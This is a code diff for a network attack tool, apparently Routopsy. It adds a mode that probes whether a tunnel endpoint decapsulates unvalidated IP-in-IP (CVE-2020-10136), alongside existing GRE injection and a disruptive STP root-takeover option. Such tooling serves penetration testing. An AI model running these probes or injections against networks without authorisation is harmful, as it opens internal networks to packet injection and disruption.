@@ -211,6 +211,60 @@ def run_gre_scan(interface, target, overlay, inner_target, inner_src, keys, time
           '    => you can inject inner packets into the network behind {}.'.format(target))
 
 
+def run_ipip_scan(interface, target, overlay, inner_target, inner_src, timeout):
+    """Self-contained IP-in-IP recon: prove an endpoint decapsulates unvalidated IP-in-IP.
+
+    Per CVE-2020-10136 (the IP-in-IP member of CERT/CC VU#199397), many endpoints
+    decapsulate any IP-in-IP packet addressed to them and route the inner packet
+    onward, without checking the outer source is their configured peer. We send an
+    IP-in-IP-wrapped ICMP echo whose inner source is our own (reachable) address
+    and watch for the echo reply to return un-encapsulated -- the signature of
+    decapsulate-and-route. Same primitive as --gre-scan, with no GRE header or key.
+    """
+    from routopsy.protocols import ipip
+
+    # Build the inner-target list: explicit --ipip-inner-target, else sweep the
+    # likely hosts of --ipip-overlay, else fall back to the endpoint's own IP.
+    if inner_target:
+        inner_targets = [inner_target]
+    elif overlay:
+        inner_targets = ipip.inner_probe_targets(overlay)
+    else:
+        inner_targets = [target]
+        print(Fore.YELLOW + Style.BRIGHT +
+              '[-]No --ipip-inner-target/--ipip-overlay; probing the endpoint IP '
+              'itself. Supply an internal target for an unambiguous result.')
+
+    src = ipip._default_inner_src(interface, inner_src)
+    print(Fore.YELLOW + Style.BRIGHT +
+          '[-]IP-in-IP recon against {} via {} - inner probes to {} (reply-to {})'.format(
+              target, interface, ','.join(inner_targets), src))
+
+    def _progress(inner_dst, hit):
+        if hit:
+            print(Fore.GREEN + Style.BRIGHT +
+                  '[+]{} decapsulated our IP-in-IP - {} replied'.format(
+                      target, hit['responder']))
+
+    hits = ipip.scan(target, inner_targets, interface, inner_src=src,
+                     timeout=timeout, progress=_progress)
+
+    if not hits:
+        print(Fore.YELLOW + Style.BRIGHT +
+              '[-]No decapsulated reply. The endpoint may validate its tunnel '
+              'source (not vulnerable), or filter the probe.')
+        return
+
+    print(Fore.GREEN + Style.BRIGHT +
+          '\n[+]{} decapsulates unvalidated IP-in-IP (CVE-2020-10136):'.format(target))
+    for h in hits:
+        print(Fore.GREEN + Style.BRIGHT +
+              '    inner target {} -> {} answered'.format(
+                  h['inner_target'], h['responder']))
+    print(Fore.GREEN + Style.BRIGHT +
+          '    => you can inject inner packets into the network behind {}.'.format(target))
+
+
 def run_gre_inject(interface, target, inner_target, inner_src, spoof_src, key,
                    count, listen):
     """Self-contained GRE injection: push an inner packet into the far network.
@@ -1121,6 +1175,10 @@ def cli():
     parser.add_argument('--gre-local-ip', required=False, metavar='CIDR', help='Inner/overlay address to assign to the kernel GRE tunnel for --gre-connect, e.g. 10.0.0.66/30 (optional).')
     parser.add_argument('--gre-route', required=False, metavar='CIDR[,CIDR...]', help='Internal destination(s) to route through the --gre-connect tunnel (e.g. an internal BGP peer /32). Comma-separated.')
     parser.add_argument('--gre-disconnect', required=False, action='store_true', help='Tear down the kernel GRE tunnel created by --gre-connect.')
+    parser.add_argument('--ipip-scan', required=False, metavar='ENDPOINT_IP', help='IP-in-IP recon (self-contained): test whether an IP-in-IP tunnel endpoint decapsulates unvalidated IP-in-IP and routes the inner packet inward (CVE-2020-10136). Sends an IP-in-IP-wrapped ICMP echo whose inner source is ours and watches for the reply to return un-encapsulated. Same primitive as --gre-scan, with no GRE header or key. Needs --interface. Pair with --ipip-inner-target or --ipip-overlay.')
+    parser.add_argument('--ipip-overlay', required=False, metavar='CIDR', help='Network expected behind the IP-in-IP endpoint (e.g. 10.20.20.0/24); Routopsy probes the likely hosts in it (.1/.254) as inner targets for --ipip-scan.')
+    parser.add_argument('--ipip-inner-target', required=False, metavar='IP', help='A single internal IP to probe as the inner destination for --ipip-scan (e.g. the endpoint\'s inside interface or a host behind it). Overrides --ipip-overlay.')
+    parser.add_argument('--ipip-inner-src', required=False, metavar='IP', help='Source address for the inner probe (must route back to you); defaults to the --interface IP. The decapsulated reply returns here.')
     parser.add_argument('--lldp-scan', required=False, action='store_true', help='L2 recon (self-contained, passive): listen for LLDP (802.1AB) announcements on --interface and report each neighbour\'s identity, model, port, management address and VLAN membership. LLDP is announce-only (~30s interval), so pair with --scan-timeout (default 35s listen).')
     parser.add_argument('--stp-scan', required=False, action='store_true', help='L2 recon (self-contained, passive): listen for STP/RSTP BPDUs on --interface and report the current root bridge, every transmitting bridge, and whether we could win the root election. Pair with --scan-timeout (default 10s).')
     parser.add_argument('--stp-takeover', required=False, action='store_true', help='L2 attack (self-contained): become the STP root bridge on --interface by emitting superior BPDUs, then verify the segment accepted us. DISRUPTIVE -- reshapes a live L2 topology. Priority via --stp-priority (default 0); hold for --scan-timeout seconds (default 30).')
@@ -1211,6 +1269,17 @@ def cli():
                 sys.exit(1)
         run_gre_connect(args.interface, args.gre_connect, args.gre_local_ip,
                         args.gre_route, gre_ckey, args.gre_disconnect)
+        sys.exit(0)
+
+    # --ipip-scan is a self-contained recon mode: probe an IP-in-IP endpoint and
+    # report whether it decapsulates unvalidated IP-in-IP (CVE-2020-10136).
+    if args.ipip_scan:
+        if not args.interface or not utility.check_if_interface_exists(args.interface):
+            print('Please provide a valid --interface for --ipip-scan.')
+            sys.exit(1)
+        run_ipip_scan(args.interface, args.ipip_scan, args.ipip_overlay,
+                      args.ipip_inner_target, args.ipip_inner_src,
+                      float(args.scan_timeout) if args.scan_timeout else 2.0)
         sys.exit(0)
 
     # --vxlan-inject is the Phase 2 companion: a self-contained overlay
